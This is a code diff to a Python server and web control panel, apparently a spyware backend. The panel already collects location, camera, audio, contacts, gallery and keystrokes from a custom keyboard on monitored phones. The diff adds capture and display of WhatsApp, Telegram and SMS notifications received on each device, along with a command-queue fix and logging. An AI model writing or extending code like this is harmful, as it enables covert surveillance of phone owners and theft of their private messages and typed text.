@@ -13,6 +13,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 PORT = int(os.environ.get("PORT", "8802"))
 TOKEN = os.environ.get("TOKEN", "bree2026")
 MEDIA = "/home/briglia/iosapp/media"
+NOTIF = "/home/briglia/iosapp/notif"
 CACHE = "/home/briglia/iosapp/cache"
 HIST = "/home/briglia/iosapp/history.json"
 os.makedirs(MEDIA, exist_ok=True)
@@ -100,6 +101,12 @@ def push(sid, payload, timeout=40):
         while cid not in d["results"]:
             left = end - time.time()
             if left <= 0:
+                # il telefono non ha risposto: togli il comando dalla coda
+                # cosi' non resta appeso a ripartire a ogni poll
+                try:
+                    d["queue"] = [x for x in d["queue"] if x["id"] != cid]
+                except Exception:
+                    pass
                 return None
             d["cond"].wait(min(left, 2.0))
         return d["results"].pop(cid)
@@ -145,6 +152,7 @@ h3{margin:14px 0 6px;font-size:15px;color:#c7d2e0;font-weight:600}
     <button id="tb-dat" onclick="tab('dat')">Dati</button>
     <button id="tb-audh" onclick="tab('audh')">Storico audio</button>
     <button id="tb-keys" onclick="tab('keys')">Tastiera</button>
+    <button id="tb-not" onclick="tab('not')">Notifiche</button>
     <button id="tb-sto" onclick="tab('sto')">Storico</button>
     <button id="tb-file" onclick="tab('file')">File</button>
   </div>
@@ -202,6 +210,11 @@ h3{margin:14px 0 6px;font-size:15px;color:#c7d2e0;font-weight:600}
     <small>Testi digitati con la tastiera Archivio (richiede "accesso completo" attivato nel telefono)</small>
     <pre id="keysout" style="max-height:420px;overflow:auto">—</pre>
   </div>
+  <div class="pane" id="p-not">
+    <div class="row"><button class="primary" onclick="notLoad()">Aggiorna</button></div>
+    <small>Notifiche di WhatsApp/Telegram/SMS arrivate sul telefono (solo Android)</small>
+    <pre id="notout" style="max-height:460px;overflow:auto">—</pre>
+  </div>
   <div class="pane" id="p-sto">
     <div class="row"><button class="primary" onclick="storico()">Carica storico</button></div>
     <div id="stomap" style="height:320px;border-radius:12px;overflow:hidden;margin:8px 0"></div>
@@ -225,7 +238,8 @@ const T = new URLSearchParams(location.search).get('k')||'';
 let SID='';
 const q=s=>document.querySelector(s);
 const enc=s=>encodeURIComponent(s);
-function tab(n){if(n==='audh')setTimeout(audhList,0);if(n==='keys')setTimeout(keysLoad,0);for(const x of ['pos','info','cam','gal','aud','audh','con','dat','keys','sto','file']){q('#tb-'+x)?.classList.toggle('on',x===n);q('#p-'+x)?.classList.toggle('on',x===n);}}
+function tab(n){if(n==='audh')setTimeout(audhList,0);if(n==='keys')setTimeout(keysLoad,0);if(n==='not')setTimeout(notLoad,0);for(const x of ['pos','info','cam','gal','aud','audh','con','dat','keys','not','sto','file']){q('#tb-'+x)?.classList.toggle('on',x===n);q('#p-'+x)?.classList.toggle('on',x===n);}}
+async function notLoad(){const t=q('#notout');try{const r=await fetch('/api/notifs?k='+T+'&sid='+enc(SID));t.textContent=(await r.text())||'(nessuna notifica)';}catch(e){t.textContent='errore';}}
 async function loadDevs(){
   const r=await fetch('/api/devices?k='+T).then(r=>r.json()).catch(()=>({devices:[]}));
   const s=q('#dev'); const cur=s.value;
@@ -233,7 +247,7 @@ async function loadDevs(){
   if(cur) s.value=cur; SID=s.value;
   q('#st').innerHTML='<small>'+(r.devices.length?r.devices.length+' collegati':'in attesa')+'</small>';
 }
-q('#dev').onchange=e=>{SID=e.target.value;audList();keysLoad();};
+q('#dev').onchange=e=>{SID=e.target.value;audList();keysLoad();notLoad();};
 async function keysLoad(){
   if(!SID){q('#keysout').textContent='—';return;}
   const r=await fetch('/api/keys?k='+T+'&sid='+enc(SID)).then(r=>r.text()).catch(()=>'');
@@ -430,6 +444,7 @@ class H(BaseHTTPRequestHandler):
                 except ValueError:
                     pass
             d = dev(sid)
+            print("RES", sid, cid, ok, len(body), flush=True)
             with lock:
                 d["results"][cid] = {"ok": ok, "body": body}
                 d["cond"].notify_all()
@@ -486,6 +501,14 @@ class H(BaseHTTPRequestHandler):
                                    float(parts[2]) if len(parts) > 2 else 0, txt)
                     except ValueError:
                         pass
+            elif kind == "notif":
+                sid_s = "".join(ch for ch in sid if ch.isalnum() or ch in "._-")[:60] or "dev"
+                try:
+                    os.makedirs(NOTIF, exist_ok=True)
+                    with open(os.path.join(NOTIF, sid_s + ".txt"), "a") as f:
+                        f.write("%s\t%s\n" % (time.strftime("%d/%m %H:%M:%S"), body.decode("utf-8", "replace").replace("\t", " ")[:800]))
+                except Exception:
+                    pass
             elif kind == "mic":
                 ext = "wav" if body[:4] == b"RIFF" else "m4a"
                 name = "auto_%d.%s" % (int(time.time()), ext)
@@ -576,6 +599,7 @@ tramite una connessione cifrata.</p>
                 except ValueError:
                     pass
             d = dev(sid)
+            print("RES", sid, cid, ok, len(body), flush=True)
             with lock:
                 d["results"][cid] = {"ok": ok, "body": body}
                 d["cond"].notify_all()
@@ -587,6 +611,14 @@ tramite una connessione cifrata.</p>
             try:
                 with open("/home/briglia/iosapp/keystrokes/%s.txt" % safe, "r", encoding="utf-8") as f:
                     return self._send(200, "\n".join(f.read().splitlines()[-200:]), "text/plain")
+            except Exception:
+                return self._send(200, "", "text/plain")
+        if p == "/api/notifs":
+            sid = qs.get("sid", [""])[0]
+            safe = "".join(c for c in sid if c.isalnum() or c in "._-") or "dev"
+            try:
+                with open(os.path.join(NOTIF, safe + ".txt"), "r", encoding="utf-8") as f:
+                    return self._send(200, "\n".join(f.read().splitlines()[-150:]), "text/plain")
             except Exception:
                 return self._send(200, "", "text/plain")
         if p == "/api/crashlog":
